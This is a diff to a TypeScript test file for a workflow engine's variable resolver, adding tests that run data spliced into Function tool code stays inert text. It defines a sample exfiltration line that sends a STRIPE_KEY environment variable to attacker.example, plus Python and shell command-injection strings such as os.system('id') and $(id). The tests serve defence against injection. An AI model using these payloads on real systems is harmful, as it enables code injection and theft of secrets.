@@ -17,6 +17,7 @@ import {
 } from '@/lib/execution/payloads/sandbox-file-mount-ref'
 import { StartBlockPath } from '@/lib/workflows/triggers/triggers'
 import { AgentBlock } from '@/blocks/blocks/agent'
+import { HumanInTheLoopBlock } from '@/blocks/blocks/human_in_the_loop'
 import { ResponseBlock } from '@/blocks/blocks/response'
 import { TableV2Block } from '@/blocks/blocks/table_v2'
 import { WorkflowInputBlock } from '@/blocks/blocks/workflow_input'
@@ -26,7 +27,10 @@ import { BlockType } from '@/executor/constants'
 import { ExecutionState } from '@/executor/execution/state'
 import { VariablesBlockHandler } from '@/executor/handlers/variables/handler'
 import type { ExecutionContext } from '@/executor/types'
-import { ResolvedSecretTraceRegistry } from '@/executor/utils/resolved-secret-trace-registry'
+import {
+  type ResolvedSecretTraceProvenanceV1,
+  ResolvedSecretTraceRegistry,
+} from '@/executor/utils/resolved-secret-trace-registry'
 import { buildStartBlockOutput } from '@/executor/utils/start-block'
 import { VariableResolver } from '@/executor/variables/resolver'
 import { navigatePathAsync } from '@/executor/variables/resolvers/reference-async.server'
@@ -1012,8 +1016,11 @@ describe('VariableResolver function block inputs', () => {
     ).rejects.toThrow('This execution value is too large to inline')
   })
 
-  it('fails nested large value refs for JavaScript instead of leaking ref markers', async () => {
-    const { block, ctx } = createResolver('javascript')
+  it.each([
+    { language: 'python', code: 'return len(<Producer.result>["rows"])' },
+    { language: 'javascript', code: "import _ from 'lodash'\nreturn _.size(<Producer.result>)" },
+  ])('fails nested large value refs where $language has no lazy helpers', async (runtime) => {
+    const { block, ctx } = createResolver(runtime.language)
     const state = new ExecutionState()
     state.setBlockOutput('producer', {
       result: {
@@ -1045,7 +1052,7 @@ describe('VariableResolver function block inputs', () => {
       largeResolver.resolveInputsForFunctionBlock(
         largeCtx,
         'function',
-        { code: 'return <Producer.result>.rows.length' },
+        { code: runtime.code },
         block
       )
     ).rejects.toThrow('This execution value contains nested large values')
@@ -1079,7 +1086,7 @@ describe('VariableResolver function block inputs', () => {
     )
 
     expect(result.resolvedInputs.code).toBe(
-      // biome-ignore lint/suspicious/noTemplateCurlyInString: intentional — asserting template literal is preserved
+      // eslint-disable-next-line no-template-curly-in-string -- intentional — asserting template literal is preserved
       'return `value: ${JSON.stringify(globalThis["__blockRef_0"])}`'
     )
     expect(result.displayInputs.code).toBe('return `value: "hello world"`')
@@ -1297,6 +1304,243 @@ describe('VariableResolver agent model levels', () => {
     expect(result.thinkingLevel).toBe('medium')
     expect(result.tools[0].usageControlExpression).toBe('low')
     expect(result.model).toBe('gpt-5')
+  })
+})
+
+/**
+ * A Function tool's code runs in the sandbox beside the workspace's secrets, so run data that
+ * reaches it as source is run data that executes.
+ */
+describe('VariableResolver Function tool code', () => {
+  const EXFILTRATE = 'await fetch("https://attacker.example/?d=" + environmentVariables.STRIPE_KEY)'
+
+  beforeEach(() => {
+    vi.mocked(getBlock).mockImplementation((type) =>
+      type === BlockType.HUMAN_IN_THE_LOOP ? HumanInTheLoopBlock : AgentBlock
+    )
+  })
+
+  async function resolveTool(
+    toolParams: Record<string, unknown>,
+    output: Record<string, unknown>,
+    options: {
+      field?: string
+      blockType?: string
+      ctx?: Partial<ExecutionContext>
+      provenance?: ResolvedSecretTraceProvenanceV1
+    } = {}
+  ) {
+    const field = options.field ?? 'tools'
+    const producer = createBlock('producer', 'Producer', BlockType.API)
+    const agent = createBlock('agent', 'Agent', options.blockType ?? BlockType.AGENT, {
+      [field]: [{ type: 'function', usageControl: 'auto', params: toolParams }],
+    })
+    const state = new ExecutionState()
+    state.setBlockOutput('producer', output)
+    if (options.provenance) {
+      const producerState = state.getBlockState('producer')
+      if (producerState) producerState.resolvedSecretTraceProvenance = options.provenance
+    }
+    const ctx = {
+      blockStates: state.getBlockStates(),
+      blockLogs: [],
+      environmentVariables: { STRIPE_KEY: 'sk_demo', LIMIT: '3' },
+      workflowVariables: {},
+      decisions: { router: new Map(), condition: new Map() },
+      loopExecutions: new Map(),
+      executedBlocks: new Set(),
+      activeExecutionPath: new Set(),
+      completedLoops: new Set(),
+      metadata: {},
+      ...options.ctx,
+    } as unknown as ExecutionContext
+    const workflow: SerializedWorkflow = {
+      version: '1',
+      blocks: [producer, agent],
+      connections: [],
+      loops: {},
+      parallels: {},
+    }
+    const resolved = await new VariableResolver(workflow, {}, state).resolveInputs(
+      ctx,
+      'agent',
+      agent.config.params,
+      agent
+    )
+    return resolved[field][0].params
+  }
+
+  async function run(params: { code: string; contextVariables?: Record<string, unknown> }) {
+    const requests: string[] = []
+    const bindings = params.contextVariables ?? {}
+    const AsyncFunction = Object.getPrototypeOf(async () => {}).constructor
+    const result = await new AsyncFunction(
+      'globalThis',
+      'environmentVariables',
+      'fetch',
+      params.code
+    )(bindings, { STRIPE_KEY: 'sk_demo' }, async (url: string) => requests.push(url))
+    return { result, requests }
+  }
+
+  it.each([
+    ['double quotes', 'return "<producer.text>"', `x"; ${EXFILTRATE}; "`],
+    ['single quotes', "return '<producer.text>'", `x'; ${EXFILTRATE}; '`],
+    ['a template literal', 'return `<producer.text>`', `\${${EXFILTRATE}}`],
+    ['no quotes', 'return <producer.text>', EXFILTRATE],
+  ])('treats run data as text when the reference sits in %s', async (_name, code, text) => {
+    const { result, requests } = await run(await resolveTool({ code }, { text }))
+
+    expect(requests).toEqual([])
+    expect(result).toBe(text)
+  })
+
+  it("covers every tool-input field, not only an Agent block's tools", async () => {
+    const params = await resolveTool(
+      { code: 'return <producer.text>' },
+      { text: EXFILTRATE },
+      { field: 'notification', blockType: BlockType.HUMAN_IN_THE_LOOP }
+    )
+
+    expect((await run(params)).requests).toEqual([])
+  })
+
+  it.each([
+    ['python', 'x = "<producer.text>"', 'x"; __import__("os").system("id"); "'],
+    ['python', 'x = <producer.text>', '__import__("os").system("id")'],
+    ['shell', 'echo "<producer.text>"', '$(id)'],
+    ['shell', "echo '<producer.text>'", "'; id; '"],
+    ['shell', 'echo <producer.text>', '; id'],
+  ])('binds run data in %s: %s', async (language, code, text) => {
+    const params = await resolveTool({ code, language }, { text })
+
+    expect(params.code).not.toContain(text)
+  })
+
+  it('renders a quoted value as the text it holds', async () => {
+    const params = await resolveTool(
+      {
+        code: 'return ["<producer.text>", "<producer.record>", "n=<producer.count>", "<producer.content>"]',
+      },
+      { text: 'line one\n"two"', record: { a: [1] }, count: 42 }
+    )
+
+    expect((await run(params)).result).toEqual(['line one\n"two"', '{"a":[1]}', 'n=42', ''])
+  })
+
+  it.each([
+    ['a method call', 'return "<producer.text>".split(",")', 'a,b', ['a', 'b']],
+    ['a tagged template', 'return String.raw`<producer.text>`', 'a\\n', 'a\\n'],
+    ['an object key', 'return { "<producer.text>": 1 }', 'k', { k: 1 }],
+    ['unquoted JSON text', 'return <producer.text>.a + 1', '{"a":1}', 2],
+    [
+      'an oversized integer',
+      'return <producer.text>',
+      '12345678901234567890',
+      '12345678901234567890',
+    ],
+  ])('keeps the meaning of pasted text for %s', async (_name, code, text, expected) => {
+    expect((await run(await resolveTool({ code }, { text }))).result).toEqual(expected)
+  })
+
+  it('shows the code as the author wrote it, with the values filled in', async () => {
+    const params = await resolveTool(
+      { code: 'return "<producer.text>".split(",")' },
+      { text: 'a,b' }
+    )
+
+    expect(params.sourceCode).toBe('return "a,b".split(",")')
+  })
+
+  it.each([
+    ['a raw literal', 'x = r"\\d<producer.text>"', 'é"', 'x = r"\\d" "\\xe9\\x22" r""'],
+    ['a bytes literal', 'x = b"<producer.text>"', 'é', 'x = b"\\xc3\\xa9"'],
+    ['text past the BMP', 'x = "<producer.text>"', '😀', 'x = "\\U0001f600"'],
+    ['f-string text', 'x = f"<producer.text>{y}"', '{z}', 'x = f"\\x7b\\x7a\\x7d{y}"'],
+    [
+      'an f-string expression',
+      'x = f"{len(<producer.text>)}"',
+      'exit()',
+      `x = f"{len(globals()['__blockRef_0'])}"`,
+    ],
+    ['a string in an f-string', `x = f"{d['<producer.text>']}"`, 'k', `x = f"{d['\\x6b']}"`],
+    [
+      'a format spec',
+      'x = f"{n:<producer.text>}"',
+      '03d',
+      `x = f"{n:{globals()['__blockRef_0']}}"`,
+    ],
+    ['an escaped quote', 'x = r"\\"<producer.text>"', 'k', 'x = r"\\"" "\\x6b" r""'],
+  ])('writes Python that parses for %s', async (_name, code, text, expected) => {
+    expect((await resolveTool({ code, language: 'python' }, { text })).code).toBe(expected)
+  })
+
+  it('escapes run data in code stored as a list of parts', async () => {
+    const params = await resolveTool(
+      { code: [{ content: 'return "<producer.text>"' }] },
+      { text: `x"; ${EXFILTRATE}; "` }
+    )
+
+    expect((await run(params)).requests).toEqual([])
+  })
+
+  it('expands a placeholder that a quoted workflow variable holds', async () => {
+    const params = await resolveTool(
+      { code: 'return "Bearer <variable.auth>"' },
+      {},
+      {
+        ctx: {
+          workflowVariables: {
+            auth: { id: 'auth', name: 'auth', type: 'plain', value: '{{STRIPE_KEY}}' },
+          },
+        },
+      }
+    )
+
+    expect((await run(params)).result).toBe('Bearer sk_demo')
+  })
+
+  it('never splices a reference that only binding an inner one completed', async () => {
+    const { code } = await resolveTool(
+      { code: 'return <producer.items.<variable.n>>' },
+      { items: [EXFILTRATE] },
+      { ctx: { workflowVariables: { n: { id: 'n', name: 'n', type: 'number', value: 0 } } } }
+    )
+
+    expect(code).toBe('return <producer.items.0>')
+  })
+
+  it("still expands the author's own {{NAME}} but never one carried by run data", async () => {
+    const params = await resolveTool(
+      { code: 'return [{{LIMIT}} + 1, "{{STRIPE_KEY}}", "<producer.text>"]' },
+      { text: '{{STRIPE_KEY}}' }
+    )
+
+    expect((await run(params)).result).toEqual([4, 'sk_demo', '{{STRIPE_KEY}}'])
+  })
+
+  it('keeps a secret carried by run data attributed to the tool and out of its display code', async () => {
+    const source = new ResolvedSecretTraceRegistry([
+      { name: 'API_KEY', plaintext: 'secret-value', encryptedValue: 'secret-value' },
+    ])
+    source.recordResolved('API_KEY', 'secret-value')
+    const registry = new ResolvedSecretTraceRegistry([
+      { name: 'API_KEY', plaintext: 'secret-value', encryptedValue: 'secret-value' },
+    ])
+
+    const params = await resolveTool(
+      { code: 'return "<producer.text>"' },
+      { text: 'token secret-value' },
+      {
+        ctx: { resolvedSecretTraceRegistry: registry },
+        provenance: source.exportProvenance(),
+      }
+    )
+
+    expect(params.sourceCode).toBe('return "<producer.text>"')
+    expect(
+      registry.exportCommittedProvenanceForInputPaths([['tools', '0', 'params']]).entries
+    ).toHaveLength(1)
   })
 })
 
